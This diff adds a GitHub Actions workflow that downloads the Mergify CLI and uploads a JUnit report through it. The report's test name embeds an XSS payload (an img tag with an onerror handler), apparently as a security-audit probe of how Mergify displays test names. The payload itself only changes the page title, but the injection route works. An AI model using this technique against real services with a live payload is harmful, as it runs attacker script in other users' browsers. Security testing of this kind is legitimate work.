@@ -1,0 +1,25 @@
+name: audit-test-row
+on:
+  workflow_dispatch:
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Upload JUnit with HTML test name via Mergify CLI
+        shell: bash
+        run: |
+          set -uo pipefail
+          mkdir -p /tmp/maudit
+          curl -sSL --max-time 60 https://github.com/Mergifyio/mergify-cli/releases/download/2026.12.26/mergify-2026.12.26-x86_64-unknown-linux-gnu.tar.gz -o /tmp/maudit/mergify.tgz
+          tar -xzf /tmp/maudit/mergify.tgz -C /tmp/maudit
+          CLI=$(find /tmp/maudit -type f -name mergify | head -1)
+          chmod +x "$CLI"
+          cat > /tmp/maudit/junit.xml <<'XML'
+          <testsuite name="audit" tests="1" failures="0" errors="0">
+            <testcase classname="audit" name="audit_xss_&lt;img src=x onerror=&quot;document.title='XSS_TESTROW'&quot;&gt;" time="0.001"/>
+          </testsuite>
+          XML
+          "$CLI" ci junit-process --repository ctfteddy-mergify-lab-e453/preaudit-fixture --test-framework audit --tests-target-branch main /tmp/maudit/junit.xml
